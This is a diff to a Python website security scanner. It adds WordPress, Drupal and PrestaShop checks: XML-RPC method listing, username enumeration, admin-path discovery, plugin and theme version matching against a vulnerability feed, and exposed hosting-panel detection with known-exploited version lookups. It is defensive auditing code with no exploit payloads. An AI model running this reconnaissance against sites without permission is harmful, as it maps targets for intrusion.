+            "severity": "high", "path": "/", "cve": "CVE-2026-60137",
+            "detail": (f"WordPress {v} is in 6.8.0-6.8.5: the WP_Query author__not_in SQL injection "
+                       f"from the wp2shell disclosure (CISA KEV). The RCE chain needs 6.9+. Fixed in 6.8.6."),
+            "confidence": "version-inference",
+        })
+
+
+def _xmlrpc_check(domain, base_sigs, findings):
+    """
+    Is WordPress XML-RPC on, and which of its risky methods does it expose?
+
+    WordPress has answered GET on xmlrpc.php with HTTP 405 and "XML-RPC server
+    accepts POST requests only" since 4.2, so a status filter of 200/401/403
+    could never see it. Presence is read from that answer; the method list
+    comes from system.listMethods, the endpoint's own self-description.
+    """
+    r = _cms_get(domain, "/xmlrpc.php", timeout=7, allow_redirects=False)
+    if r is None:
+        return
+    if b"XML-RPC server accepts POST requests only" not in (r.content or b""):
+        return
+    body = ('<?xml version="1.0"?><methodCall><methodName>system.listMethods'
+            '</methodName><params></params></methodCall>')
+    rp = _cms_get(domain, "/xmlrpc.php", method="POST", data=body, timeout=8,
+                  allow_redirects=False, headers={"Content-Type": "text/xml"})
+    methods = []
+    if rp is not None and rp.status_code == 200 and b"<methodResponse" in (rp.content or b""):
+        methods = re.findall(r'<string>([\w.]+)</string>', rp.text or "")
+    risky = [m for m in ("system.multicall", "pingback.ping", "wp.getUsersBlogs")
+             if m in methods]
+    sev = "medium" if ("system.multicall" in risky or "pingback.ping" in risky) else "low"
+    detail = "XML-RPC is enabled."
+    if methods:
+        detail += f" {len(methods)} methods exposed"
+        if risky:
+            detail += (": " + ", ".join(risky)
+                       + " (multicall lets one request try hundreds of passwords; "
+                         "pingback can be abused to make the site send requests).")
+        else:
+            detail += "."
+    findings.append({
+        "name": "WordPress: XML-RPC enabled", "severity": sev,
+        "path": "/xmlrpc.php", "status": r.status_code,
+        "size": len(r.content or b""), "url": r.url,
+        "detail": detail, "methods": methods[:80], "confidence": "confirmed",
+    })
+
+
+def _prestashop_robots_admin(domain, findings):
+    """robots.txt naming a renamed admin directory (only then is it a finding)."""
+    r = _cms_get(domain, "/robots.txt", timeout=7, allow_redirects=False)
+    if r is None or r.status_code != 200 or _looks_like_html(r.content or b""):
+        return
+    m = re.search(r'(?im)^\s*Disallow:\s*/((?:admin[a-z0-9_-]{3,})|(?:[a-z0-9_-]{3,}admin[a-z0-9_-]*))/',
+                  r.text or "")
+    if m:
+        findings.append({
+            "name": "PrestaShop: robots.txt reveals the admin directory",
+            "severity": "low", "path": "/robots.txt", "status": 200,
+            "size": len(r.content or b""), "url": r.url,
+            "detail": f"Disallow line names /{m.group(1)}/, which looks like the renamed back office.",
+            "confidence": "confirmed",
+        })
+
+
+def _cms_enumerate_wordpress(domain, findings, home=None):
+    """Users, plugins and themes, from what WordPress already publishes."""
+    out = {"users": [], "plugins": [], "themes": [], "user_source": None}
+
+    def _users_from(path):
+        r = _cms_get(domain, path)
+        if r is None or r.status_code != 200 or "json" not in (r.headers.get("Content-Type") or "").lower():
+            return []
         try:
-            for u in (r.json() or [])[:50]:
-                if isinstance(u, dict) and (u.get("slug") or u.get("name")):
-                    out["users"].append({"id": u.get("id"),
-                                         "name": str(u.get("name", ""))[:60],
-                                         "slug": str(u.get("slug", ""))[:60]})
+            data = r.json()
         except Exception:
-            pass
+            return []
+        users = []
+        for u in (data if isinstance(data, list) else [])[:50]:
+            if isinstance(u, dict) and (u.get("slug") or u.get("name")):
+                users.append({"id": u.get("id"), "name": str(u.get("name", ""))[:60],
+                              "slug": str(u.get("slug", ""))[:60]})
+        return users
+
+    # The REST API is WordPress's own public endpoint; ?rest_route= reaches it
+    # on sites without pretty permalinks.
+    for path in ("/wp-json/wp/v2/users", "/?rest_route=/wp/v2/users"):
+        out["users"] = _users_from(path)
+        if out["users"]:
+            out["user_source"] = path
+            break
+
+    # ?author=N redirects to /author/<slug>/ when the REST route is closed.
+    if not out["users"]:
+        for n in (1, 2, 3):
+            r = _cms_get(domain, f"/?author={n}", timeout=6, allow_redirects=False)
+            loc = (r.headers.get("Location") or "") if r is not None else ""
+            m = re.search(r'/author/([a-z0-9_.\-]{1,60})/?', loc, re.I)
+            if r is not None and r.status_code in (301, 302) and m:
+                out["users"].append({"id": n, "name": "", "slug": m.group(1)})
+        if out["users"]:
+            out["user_source"] = "/?author=N"
+
     if out["users"]:
         findings.append({
-            "name": "WordPress user enumeration via REST API",
-            "severity": "medium", "path": "/wp-json/wp/v2/users",
-            "detail": f"{len(out['users'])} username(s) exposed: "
+            "name": "WordPress user enumeration",
+            "severity": "medium", "path": out["user_source"],
+            "detail": f"{len(out['users'])} username(s) exposed via {out['user_source']}: "
                       + ", ".join(u["slug"] for u in out["users"][:6]),
             "confidence": "confirmed",
         })
 
-    # Plugins and themes, read out of the homepage rather than guessed. Brute
-    # forcing a plugin list is thousands of requests; the page names the ones
-    # actually loaded.
-    home = _cms_get(domain, "/")
+    # Plugins and themes, read out of the homepage rather than guessed.
+    if home is None:
+        home = _cms_get(domain, "/")
     body = (home.text if home is not None else "") or ""
-    for kind, pat in (("plugins", r'/wp-content/plugins/([a-z0-9_\-]{2,40})/'),
-                      ("themes", r'/wp-content/themes/([a-z0-9_\-]{2,40})/')):
-        names = sorted({m.group(1).lower() for m in _re.finditer(pat, body, _re.I)})
+    for kind, pat in (("plugins", r'/wp-content/plugins/([a-z0-9_\-]{2,60})/'),
+                      ("themes", r'/wp-content/themes/([a-z0-9_\-]{2,60})/')):
+        names = sorted({m.group(1).lower() for m in re.finditer(pat, body, re.I)})
         out[kind] = [{"name": n, "version": None} for n in names[:40]]
 
     # Version each one from its own readme, which is where WordPress keeps it.
     def _ver(item, kind):
-        for fn in ("readme.txt", "README.txt", "style.css"):
+        files = ("readme.txt", "README.txt") if kind == "plugins" else ("style.css",)
+        for fn in files:
             rr = _cms_get(domain, f"/wp-content/{kind}/{item['name']}/{fn}", timeout=6)
-            if rr is None or rr.status_code != 200:
+            if rr is None or rr.status_code != 200 or _looks_like_html(rr.content or b""):
                 continue
-            try:
-                t = rr.text or ""
-            except Exception:
-                continue
-            m = _re.search(r'(?:Stable tag|Version):\s*([\d.]+)', t, _re.I)
+            t = rr.text or ""
+            pat = r'(?im)^\s*Stable tag:\s*([\d.]+)' if kind == "plugins" else r'(?im)^\s*Version:\s*([\d.]+)'
+            m = re.search(pat, t)
             if m:
                 item["version"] = m.group(1)
                 return item
@@ -11596,12 +13647,119 @@ def _cms_enumerate_wordpress(domain, findings):
     return out
 
 
+def _drupal_jsonapi_users(domain, findings):
+    """Drupal JSON:API user listing, when anonymous access is allowed."""
+    r = _cms_get(domain, "/jsonapi/user/user", timeout=7, allow_redirects=False)
+    if r is None or r.status_code != 200:
+        return []
+    if "json" not in (r.headers.get("Content-Type") or "").lower():
+        return []
+    try:
+        data = (r.json() or {}).get("data") or []
+    except Exception:
+        return []
+    users = []
+    for u in data[:50]:
+        attrs = (u or {}).get("attributes") or {}
+        name = attrs.get("display_name") or attrs.get("name")
+        if name:
+            users.append({"id": u.get("id"), "name": str(name)[:60], "slug": str(attrs.get("name") or "")[:60]})
+    if users:
+        findings.append({
+            "name": "Drupal user enumeration via JSON:API",
+            "severity": "medium", "path": "/jsonapi/user/user",
+            "detail": f"{len(users)} user(s) listed anonymously: "
+                      + ", ".join(u["name"] for u in users[:6]),
+            "confidence": "confirmed",
+        })
+    return users
+
+
+# ── WordPress plugin and theme CVEs, from Wordfence Intelligence (v3) ──
+# Versions 1 and 2 of the feed were switched off on 9 March 2026; v3 needs a
+# free API key from a wordfence.com account. The feed is cached on disk for a
+# day because it is large and the same for every scan.
+_WF_FEED_URL = "https://www.wordfence.com/api/intelligence/v3/vulnerabilities/scanner"
+
+
+def _wordfence_feed():
+    key = os.environ.get("WORDFENCE_API_KEY", "").strip()
+    if not key or not HAS_REQUESTS:
+        return None
+    import time as _t
+    cache_dir = os.path.join(os.path.expanduser("~"), ".kumo", "cache")
+    path = os.path.join(cache_dir, "wordfence-scanner.json")
+    try:
+        if os.path.exists(path) and _t.time() - os.path.getmtime(path) < 86400:
+            with open(path) as fh:
+                return json.load(fh)
+    except Exception:
+        pass
+    try:
+        r = requests.get(_WF_FEED_URL, headers={"Authorization": f"Bearer {key}"}, timeout=60)
+        if r.status_code != 200:
+            return None
+        data = r.json()
+        os.makedirs(cache_dir, exist_ok=True)
+        with open(path, "w") as fh:
+            json.dump(data, fh)
+        return data
+    except Exception:
+        return None
+
+
+def _wf_affected(version, ranges):
+    """True if version falls in any Wordfence affected_versions range."""
+    for rng in (ranges or {}).values():
+        lo, hi = rng.get("from_version", "*"), rng.get("to_version", "*")
+        if lo not in ("*", "", None):
+            c = _vcmp(version, lo)
+            if c is None or c < 0 or (c == 0 and not rng.get("from_inclusive", True)):
+                continue
+        if hi not in ("*", "", None):
+            c = _vcmp(version, hi)
+            if c is None or c > 0 or (c == 0 and not rng.get("to_inclusive", True)):
+                continue
+        return True
+    return False
+
+
+def _wp_component_vulns(components, feed):
+    """Match (kind, slug, version) components against the Wordfence feed."""
+    if not feed or not components:
+        return []
+    want = {(k, s): v for k, s, v in components if v}
+    out = []
+    records = feed.values() if isinstance(feed, dict) else feed
+    for rec in records:
+        if not isinstance(rec, dict):
+            continue
+        for sw in rec.get("software") or []:
+            key = (sw.get("type"), sw.get("slug"))
+            v = want.get(key)
+            if v and _wf_affected(v, sw.get("affected_versions")):
+                cvss = (rec.get("cvss") or {})
+                score = cvss.get("score")
+                sev = ("critical" if (score or 0) >= 9 else "high" if (score or 0) >= 7
+                       else "medium" if (score or 0) >= 4 else "low")
+                out.append({
+                    "name": f"WordPress {sw.get('type')} {sw.get('slug')} {v}: {rec.get('title', 'known vulnerability')}"[:180],
+                    "severity": sev, "path": f"/wp-content/{sw.get('type')}s/{sw.get('slug')}/",
+                    "detail": (f"Affected version {v}. "
+                               + (f"Patched in {', '.join(sw.get('patched_versions') or [])}. "
+                                  if sw.get("patched_versions") else "No patch listed. ")
+                               + "Source: Wordfence Intelligence."),
+                    "cve": rec.get("cve"), "cvss": score,
+                    "confidence": "version-inference",
+                })
+    return out
+
+
 def _cms_probe_paths(domain, cms, base_sigs, brand, findings):
     """Probe the CMS's own sensitive paths, with the usual suppression."""
-    probed = 0
 
     def one(item):
-        path, label, sev = item
+        path, label, sev, kind = item
         r = _cms_get(domain, path, timeout=7, allow_redirects=False)
         if r is None:
             return None
@@ -11609,74 +13767,84 @@ def _cms_probe_paths(domain, cms, base_sigs, brand, findings):
             return None
         if _looks_soft_404(r):
             return None
-        if r.status_code not in (200, 401, 403):
-            return None
+        status = r.status_code
         content = r.content or b""
-        if not content:
-            return None
 
-        # A directory-listing finding has to actually be a listing.
-        if path.endswith("/") and "listing" in label:
-            if not any(m in content for m in _DIRLIST_MARKERS):
+        if kind == "file":
+            # a file exists only if it is served: 401/403 on *.bak or ~ is the
+            # WAF or htaccess talking, not proof the file is there
+            if status != 200 or not content:
                 return None
-
-        # A path that answers but says the feature is switched off is not an
-        # exposure. Checked before the positive markers, because the refusal
-        # page usually satisfies those too.
-        anti = _CMS_PATH_ANTI_MARKERS.get(path)
-        if anti and r.status_code == 200:
-            if any(m in content for m in anti):
+            markers = _CMS_PATH_MARKERS.get(path)
+            if markers and not _markers_ok(content, markers):
                 return None
-
-        markers = _CMS_PATH_MARKERS.get(path)
-        if markers and r.status_code == 200:
-            if not any(m in content for m in markers):
+            if _looks_like_html(content) and not path.endswith(".php"):
                 return None
-            # a backup of a PHP config that comes back as rendered HTML is the
-            # app's error page, not the file
             if path.endswith((".bak", "~", ".old", ".save", ".swp")) and _looks_like_html(content):
                 return None
+        elif kind == "dir":
+            if status != 200 or not any(m in content for m in _DIRLIST_MARKERS):
+                return None
+            markers = _CMS_PATH_MARKERS.get(path)
+            if markers and not _markers_ok(content, markers):
+                return None
+        else:  # page
+            if status not in (200, 401, 403):
+                return None
+            if status == 200:
+                anti = _CMS_PATH_ANTI_MARKERS.get(path)
+                if anti and any(m in content for m in anti):
+                    return None
+                markers = _CMS_PATH_MARKERS.get(path)
+                if markers and not _markers_ok(content, markers):
+                    return None
+                # the site's own templated page answering for this path
+                if brand and not markers and _is_site_own_page(r, brand):
+                    return None
+            else:
+                # a blocked page says it exists, nothing more
+                sev = "info"
 
-        sev2 = sev
-        if r.status_code in (401, 403):
-            sev2 = {"critical": "high", "high": "medium",
-                    "medium": "low", "low": "info"}.get(sev, sev)
         return {
             "name": f"{_cms_name(cms)}: {label}",
-            "severity": sev2, "path": path,
-            "status": r.status_code, "size": len(content),
+            "severity": sev, "path": path,
+            "status": status, "size": len(content),
             "url": r.url,
-            "detail": label + (" [requires auth]" if r.status_code in (401, 403) else ""),
+            "detail": label + (" [exists, access blocked]" if status in (401, 403) else ""),
             "confidence": "confirmed",
         }
 
     items = _CMS_PATHS.get(cms, [])
     with concurrent.futures.ThreadPoolExecutor(max_workers=8) as ex:
         for res in ex.map(one, items):
-            probed += 1
             if res:
                 findings.append(res)
-    return probed
+    return len(items)
 
 
 def scan_cms(domain):
     """
     CMS-aware deep scan.
 
-    Identifies WordPress, Joomla or Drupal, then runs only that CMS's checks:
-    version, its own sensitive paths, and what it publishes about itself
-    (WordPress users, plugins and themes). Nothing CMS-specific runs unless
-    detection is confident, so a Drupal site is never probed for WordPress
-    paths.
+    Identifies WordPress, Joomla, Drupal, PrestaShop or Magento, then runs only
+    that CMS's checks: version (and how far behind the latest release it is),
+    its own sensitive paths, and what it publishes about itself. Nothing
+    CMS-specific runs unless detection is confident, so a Drupal site is never
+    probed for WordPress paths.
     """
     if not HAS_REQUESTS:
         return {"error": "requests required"}
 
-    det = _cms_detect(domain)
+    # One homepage fetch and one catch-all baseline, shared by every step.
+    home = _cms_get(domain, "/")
+    base_sigs = _catchall_baseline(domain)
+
+    det = _cms_detect(domain, home=home, base_sigs=base_sigs)
     result = {
         "cms": det["cms"], "confidence": det["confidence"],
         "detection_score": det["score"], "signals": det["signals"],
         "candidates": det["candidates"], "version": None, "version_source": None,
+        "latest_version": None,
         "findings": [], "users": [], "plugins": [], "themes": [],
         "paths_probed": 0, "severity_counts": {},
         "platforms": [], "not_deep_scanned": [], "addons": [],
@@ -11685,44 +13853,28 @@ def scan_cms(domain):
         result["error"] = det["error"]
         return result
 
-    # One homepage fetch, shared between platform fingerprinting and the brand
-    # check below, rather than a request each.
-    _home = None
-    try:
-        _home = _cms_get(domain, "/")
-    except Exception:
-        pass
-
-    # The deep scan knows three platforms; the fingerprint table knows twenty.
-    # Run it so a Magento or Shopify site is named instead of coming back
-    # blank, which would read as "nothing here".
-    if _home is not None:
+    if home is not None:
         try:
             result["platforms"] = _platform_fingerprint(
-                _home.text[:100000], dict(_home.headers),
-                {c.name: c.value for c in _home.cookies})
+                home.text[:100000], dict(home.headers),
+                {c.name: c.value for c in home.cookies})
         except Exception:
             pass
 
-    # Storefront add-ons (WooCommerce on WordPress, Stripe anywhere) are not
-    # rival platforms, so they are listed separately rather than reported as
-    # a CMS nobody scanned.
     result["addons"] = [p for p in result["platforms"] if p in _WW_ECOM_SIGS]
     result["not_deep_scanned"] = [p for p in result["platforms"]
                                   if p not in _CMS_DEEP_SCANNED
                                   and p not in _WW_ECOM_SIGS]
+    deep_list = ", ".join(sorted(_CMS_DEEP_SCANNED))
 
     if not det["cms"]:
         if result["not_deep_scanned"]:
-            # Identified, but there are no checks for it yet. Say so plainly:
-            # silence here would be read as a clean result.
             names = ", ".join(result["not_deep_scanned"])
             result["note"] = (
                 f"{names} identified, but Kumo has no deep checks for "
                 f"{'it' if len(result['not_deep_scanned']) == 1 else 'them'} yet. "
-                f"Deep checks cover WordPress, Joomla and Drupal.")
+                f"Deep checks cover {deep_list}.")
         else:
-            # Say what was seen rather than nothing, so a near miss is debuggable.
             result["note"] = ("No CMS identified. Weak signals: "
                               + (", ".join(f"{k}={v}" for k, v in det["candidates"].items())
                                  or "none")) if det["candidates"] else "No CMS identified."
@@ -11731,7 +13883,7 @@ def scan_cms(domain):
     cms = det["cms"]
     findings = result["findings"]
 
-    ver = _cms_version(domain, cms)
+    ver = _cms_version(domain, cms, home=home, base_sigs=base_sigs)
     result["version"] = ver["version"]
     result["version_source"] = ver["source"]
     if ver["version"]:
@@ -11739,12 +13891,18 @@ def scan_cms(domain):
             "name": f"{_cms_name(cms)} version disclosed",
             "severity": "low", "path": ver["source"],
             "detail": f"{_cms_name(cms)} {ver['version']} (from {ver['source']})",
-            # read from what the site states; a backported patch may not change it
             "confidence": "version-inference",
         })
+        latest = _cms_latest(cms)
+        result["latest_version"] = latest
+        od = _outdated_finding(cms, ver["version"], latest)
+        if od:
+            findings.append(od)
+        if cms == "joomla":
+            _joomla_kev_checks(domain, ver["version"], findings)
+        elif cms == "wordpress":
+            _wp_two_shell_checks(ver["version"], findings)
 
-    # Independent corroboration: the fingerprint table reached the same
-    # conclusion from different patterns, or it did not. Both are worth saying.
     _name = _cms_name(cms)
     if result["platforms"]:
         if _name in result["platforms"]:
@@ -11755,20 +13913,35 @@ def scan_cms(domain):
                 f"detected {_name}, but fingerprinting also matched "
                 f"{', '.join(result['not_deep_scanned'])}")
 
-    base_sigs = _catchall_baseline(domain)
     brand = None
     try:
-        brand = _site_brand(domain, _home) if _home is not None else None
+        brand = _site_brand(domain, home) if home is not None else None
     except Exception:
         pass
 
     result["paths_probed"] = _cms_probe_paths(domain, cms, base_sigs, brand, findings)
 
     if cms == "wordpress":
-        enum = _cms_enumerate_wordpress(domain, findings)
+        _xmlrpc_check(domain, base_sigs, findings)
+        result["paths_probed"] += 1
+        enum = _cms_enumerate_wordpress(domain, findings, home=home)
         result["users"] = enum["users"]
         result["plugins"] = enum["plugins"]
         result["themes"] = enum["themes"]
+        feed = _wordfence_feed()
+        if feed is not None:
+            comps = ([("plugin", p["name"], p["version"]) for p in enum["plugins"]]
+                     + [("theme", t["name"], t["version"]) for t in enum["themes"]])
+            findings.extend(_wp_component_vulns(comps, feed))
+            result["vuln_feed"] = "Wordfence Intelligence v3"
+        else:
+            result["vuln_feed"] = None
+    elif cms == "prestashop":
+        _prestashop_robots_admin(domain, findings)
+        result["paths_probed"] += 1
+    elif cms == "drupal":
+        result["users"] = _drupal_jsonapi_users(domain, findings)
+        result["paths_probed"] += 1
 
     counts = {}
     for f in findings:
@@ -11796,9 +13969,11 @@ def scan_cms(domain):
 #   1. A hosting company's own website mentions cPanel and Plesk constantly.
 #      Detection therefore matches a panel's login interface — its title, its
 #      cookies, its specific markup — never the product name in page text.
-#   2. Cloudflare proxies 2082, 2083, 2086, 2087, 2095, 2096 and 8443 for every
-#      domain it fronts. An open 2083 on a Cloudflare-fronted site is the edge,
-#      not the customer's cPanel, so a port alone is never a detection.
+#   2. Cloudflare accepts connections on 2052-2096, 8080, 8443 and 8880 for
+#      every domain it fronts. An open 2083 on a Cloudflare-fronted site is the
+#      edge, so a port alone is never a detection; but the edge forwards HTTP on
+#      those ports to the origin, so a login page that comes back IS the
+#      customer's panel and is still reported.
 
 _PANEL_UA = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
                            "(KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36",
@@ -11927,30 +14102,71 @@ _PANELS = {
     },
 }
 
-# Ports Cloudflare proxies for any domain it fronts. On a CDN-fronted target an
-# open port here says nothing about the origin.
-_CDN_PROXIED_PANEL_PORTS = {2082, 2083, 2086, 2087, 2095, 2096, 8443, 8880}
+# Ports a CDN edge answers for every domain it fronts. On a CDN-fronted target
+# an open TCP port here says nothing about the origin. Shared with the ports
+# module so the two lists cannot drift apart again (this one used to miss 8080,
+# ISPConfig's port, which Cloudflare proxies).
+_CDN_PROXIED_PANEL_PORTS = set(_CLOUDFLARE_EDGE_PORTS) - {80, 443}
+
+# Hostnames cPanel creates for every account. They are often left unproxied
+# ("grey cloud") and point straight at the origin, so they reach the panel even
+# when the main domain sits behind a CDN.
+_CPANEL_SERVICE_HOSTS = ("cpanel", "webmail", "whm", "webdisk")
+
+# Per-panel version patterns: (where, regex). "header" reads response headers.
+_PANEL_VERSIONS = {
+    "Plesk": [("body", r'Plesk\s+(?:Obsidian|Onyx)\s+v?([\d.]+)')],
+    "cPanel": [("body", r'cPanel[^\d<]{0,12}(\d+\.\d+[\d.]*)')],
+    "WHM": [("body", r'WHM[^\d<]{0,12}(\d+\.\d+[\d.]*)')],
+    "DirectAdmin": [("body", r'DirectAdmin\s+v?(\d+\.\d+[\d.]*)')],
+    "Webmin": [("header", r'MiniServ/([\d.]+)'), ("body", r'Webmin\s+v?(\d+\.\d+)')],
+    "Usermin": [("header", r'MiniServ/([\d.]+)')],
+    "Virtualmin": [("header", r'MiniServ/([\d.]+)')],
+    "CyberPanel": [("body", r'CyberPanel\s+v?(\d+\.\d+[\d.]*)')],
+    "ISPConfig": [("body", r'ISPConfig\s+v?(\d+\.\d+[\d.]*)')],
+    "CentOS Web Panel": [("body", r'(?:CWP|Control Web Panel)[^\d<]{0,30}(0\.9\.8\.\d+)')],
+}
+
+# Known-exploited versions (CISA KEV). Detection only: the version read from the
+# panel is compared with the fixed release.
+_PANEL_KEV = {
+    "Webmin": [("CVE-2019-15107", None, "1.920",
+                "password_change.cgi command injection, fixed in 1.930")],
+    "CentOS Web Panel": [("CVE-2022-44877", None, "0.9.8.1146",
+                          "unauthenticated command injection in the login page, fixed in 0.9.8.1147")],
+}
 
 
-def _panel_http(domain, port, path="/", timeout=6):
-    """Fetch a path on a specific port, https first then http."""
+def _panel_http(domain, port, path="/", timeout=6, panel=None):
+    """
+    Fetch a path on a specific port.
+
+    Both schemes are tried until one answers with the panel's signature. The
+    old version kept the first answer it got, and Webmin in SSL mode answers
+    plain HTTP with "This web server is running in SSL mode": a normal 200,
+    so HTTPS was never tried and Webmin was never found.
+    """
     if not HAS_REQUESTS:
         return None
-    schemes = ("https", "http") if port not in (2082, 2086, 2095, 8880, 10000, 20000) \
-        else ("http", "https")
+    hostport = f"{domain}:{port}" if port else domain
+    plain_first = port in (2082, 2086, 2095, 8880, 2052, 8080)
+    schemes = ("http", "https") if plain_first else ("https", "http")
+    first = None
     for scheme in schemes:
         try:
-            return requests.get(f"{scheme}://{domain}:{port}{path}",
-                                headers=_PANEL_UA, timeout=timeout,
-                                verify=False, allow_redirects=True)
+            r = requests.get(f"{scheme}://{hostport}{path}", headers=_PANEL_UA,
+                             timeout=timeout, verify=False, allow_redirects=True)
         except Exception:
             continue
-    return None
+        if first is None:
+            first = r
+        if panel is None or _panel_match(r, panel):
+            return r
+    return first
 
 
 def _panel_match(resp, panel):
     """Which of a panel's signatures this response satisfies."""
-    import re as _re
     if resp is None:
         return []
     try:
@@ -11961,30 +14177,40 @@ def _panel_match(resp, panel):
     hits = []
     for where, pattern, label in panel["sig"]:
         hay = headers if where == "header" else body
-        if _re.search(pattern, hay, _re.I):
+        if re.search(pattern, hay, re.I):
             hits.append(label)
     return hits
 
 
-def _panel_version(resp):
-    """Panel version, when the login page states one."""
-    import re as _re
+def _panel_version(resp, name=None):
+    """Panel version, when the login page or its server header states one."""
     if resp is None:
         return None
     try:
         body = (resp.text or "")[:200_000]
     except Exception:
-        return None
-    for pat in (r'Plesk\s+(?:Obsidian|Onyx)\s+v?([\d.]+)',
-                r'cPanel[^\d]{0,12}(\d+\.\d+[\d.]*)',
-                r'DirectAdmin\s+v?([\d.]+)',
-                r'Webmin\s+v?([\d.]+)',
-                r'CyberPanel\s+v?([\d.]+)',
-                r'ISPConfig\s+v?([\d.]+)'):
-        m = _re.search(pat, body, _re.I)
+        body = ""
+    headers = "\n".join(f"{k}: {v}" for k, v in resp.headers.items())
+    pats = _PANEL_VERSIONS.get(name) if name else [p for v in _PANEL_VERSIONS.values() for p in v]
+    for where, pat in pats or []:
+        m = re.search(pat, headers if where == "header" else body, re.I)
         if m:
             return m.group(1)
     return None
+
+
+def _panel_kev(name, version):
+    """KEV entries whose affected range contains this panel version."""
+    out = []
+    if not version:
+        return out
+    for cve, lo, hi, why in _PANEL_KEV.get(name, []):
+        if lo and (_vcmp(version, lo) or 0) < 0:
+            continue
+        c = _vcmp(version, hi)
+        if c is not None and c <= 0:
+            out.append({"cve": cve, "why": why})
+    return out
 
 
 def scan_control_panels(domain):
@@ -11992,21 +14218,22 @@ def scan_control_panels(domain):
     Find hosting control panels exposed on the target.
 
     A control panel administers the whole server, so one reachable from the
-    internet is worth reporting even when it is only a login page: it is the
-    broadest administrative surface a host has, and the usual expectation is
-    that it is restricted by IP or sits behind a VPN.
+    internet is worth reporting even when it is only a login page; it is
+    medium by default (normal on shared hosting) and high when its version is
+    known-exploited.
 
     Detection matches a panel's login interface, never the product name in page
-    text, because a hosting provider's own site mentions cPanel and Plesk on
-    every page. Ports are checked for reachability first, and on a CDN-fronted
-    target the ports Cloudflare proxies are excluded, since an open 2083 there
-    belongs to the edge rather than the origin.
+    text. On a CDN-fronted target the proxied ports are still asked over HTTP,
+    because the edge forwards them to the origin: a cPanel login coming back
+    through it is the customer's cPanel. Only the bare "port is open" signal is
+    ignored there, since the edge accepts those connections for every domain.
     """
     if not HAS_REQUESTS:
         return {"error": "requests required"}
 
     result = {"domain": domain, "panels": [], "ports_open": [], "ports_checked": 0,
-              "cdn": None, "cdn_note": "", "findings": [], "notes": []}
+              "cdn": None, "cdn_note": "", "findings": [], "notes": [],
+              "service_hosts": []}
 
     ips = resolve(domain) or {}
     target_ip = (ips.get("v4") or [None])[0]
@@ -12018,57 +14245,75 @@ def scan_control_panels(domain):
     result["cdn"] = cdn
 
     all_ports = sorted({p for v in _PANELS.values() for p in v["ports"]})
-    skip = set()
+    edge_ports = set()
     if cdn:
-        skip = _CDN_PROXIED_PANEL_PORTS
-        result["cdn_note"] = (
-            f"{domain} resolves to the {cdn} edge. Ports "
-            f"{', '.join(str(p) for p in sorted(skip))} are proxied by {cdn} for "
-            f"every domain it fronts, so they are excluded: an open port there "
-            f"is the edge, not this origin's control panel.")
-        result["notes"].append(result["cdn_note"])
-    probe_ports = [p for p in all_ports if p not in skip]
-    result["ports_checked"] = len(probe_ports)
+        edge_ports = _CDN_PROXIED_PANEL_PORTS if cdn == "cloudflare" else set()
+        if edge_ports:
+            result["cdn_note"] = (
+                f"{domain} resolves to the {cdn} edge, which accepts connections on "
+                f"{', '.join(str(p) for p in sorted(edge_ports & set(all_ports)))} for every "
+                f"domain it fronts. Those ports are still asked over HTTP (the edge forwards "
+                f"them to the origin), but an open port alone is not reported.")
+            result["notes"].append(result["cdn_note"])
+    result["ports_checked"] = len(all_ports)
 
     def _open(port):
         try:
-            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            s.settimeout(2.5)
-            ok = s.connect_ex((target_ip, port)) == 0
-            s.close()
-            return port if ok else None
+            with socket.create_connection((target_ip, port), timeout=2.5):
+                return port
         except Exception:
             return None
 
-    if probe_ports:
-        with concurrent.futures.ThreadPoolExecutor(max_workers=min(16, len(probe_ports))) as ex:
-            result["ports_open"] = sorted(p for p in ex.map(_open, probe_ports) if p)
+    # Reuse the port scan of this run when there is one: it already connected
+    # to most panel ports, against the same address. Only the panel ports it
+    # does not cover are connected to here.
+    known_open, to_connect = set(), list(all_ports)
+    ps = shared_get("ports", domain, timeout=_env_int("KUMO_PANEL_WAIT", 300, 0))
+    if ps and not ps.get("error") and ps.get("target_ip") == target_ip:
+        scanned = {r.get("port") for r in ps.get("results", []) if isinstance(r, dict)}
+        known_open = {p.get("port") for p in ps.get("open", []) if isinstance(p, dict)} & set(all_ports)
+        to_connect = [p for p in all_ports if p not in scanned]
+        result["ports_reused"] = len(all_ports) - len(to_connect)
+        result["notes"].append(
+            f"Reused the port scan for {result['ports_reused']} of {len(all_ports)} panel ports; "
+            f"connected to the other {len(to_connect)} here.")
+    opened = set()
+    if to_connect:
+        with concurrent.futures.ThreadPoolExecutor(max_workers=min(16, len(to_connect))) as ex:
+            opened = {p for p in ex.map(_open, to_connect) if p}
+    result["ports_open"] = sorted(known_open | opened)
+    result["ports_connected"] = len(to_connect)
 
-    # Build the probe list: open panel ports, plus panel paths on 80/443.
-    # Path probes on 80/443 go through the same suppression as the rest of
-    # Kumo: a host that answers every path with its homepage would otherwise
-    # match a panel on whatever that homepage happens to contain.
     base_sigs = _catchall_baseline(domain)
 
     jobs = []
     for name, panel in _PANELS.items():
         for port in panel["ports"]:
             if port in result["ports_open"]:
-                jobs.append((name, port, "/"))
+                jobs.append((name, domain, port, "/"))
         for path in panel["paths"]:
-            jobs.append((name, None, path))
+            jobs.append((name, domain, None, path))
 
-    seen = {}
+    # cPanel's own service hostnames
+    for sub in _CPANEL_SERVICE_HOSTS:
+        host = f"{sub}.{domain}"
+        sips = _host_ips(host)
+        if not sips:
+            continue
+        behind = bool(_cdn_identity(sips[0]))
+        result["service_hosts"].append({"host": host, "ip": sips[0], "behind_cdn": behind,
+                                        "origin_exposed": bool(cdn) and not behind})
+        for name in ("cPanel", "WHM", "cPanel Webmail"):
+            jobs.append((name, host, None, "/"))
 
     def probe(job):
-        name, port, path = job
+        name, host, port, path = job
         panel = _PANELS[name]
         if port:
-            r = _panel_http(domain, port, "/")
+            r = _panel_http(host, port, "/", panel=panel)
         else:
-            r = _cms_get(domain, path, timeout=6)
-            if r is not None and path not in ("/",):
-                # the homepage returned for a panel path proves nothing
+            r = _cms_get(host, path, timeout=6)
+            if r is not None and path != "/" and host == domain:
                 if _is_catchall(r, base_sigs, path) or _looks_soft_404(r):
                     return None
         hits = _panel_match(r, panel)
@@ -12078,46 +14323,70 @@ def scan_control_panels(domain):
             size = len(r.content or b"")
         except Exception:
             size = None
-        return {"panel": name, "port": port, "path": path if not port else "/",
-                "url": getattr(r, "url", ""), "status": r.status_code,
-                "size": size,
-                "signals": hits, "version": _panel_version(r),
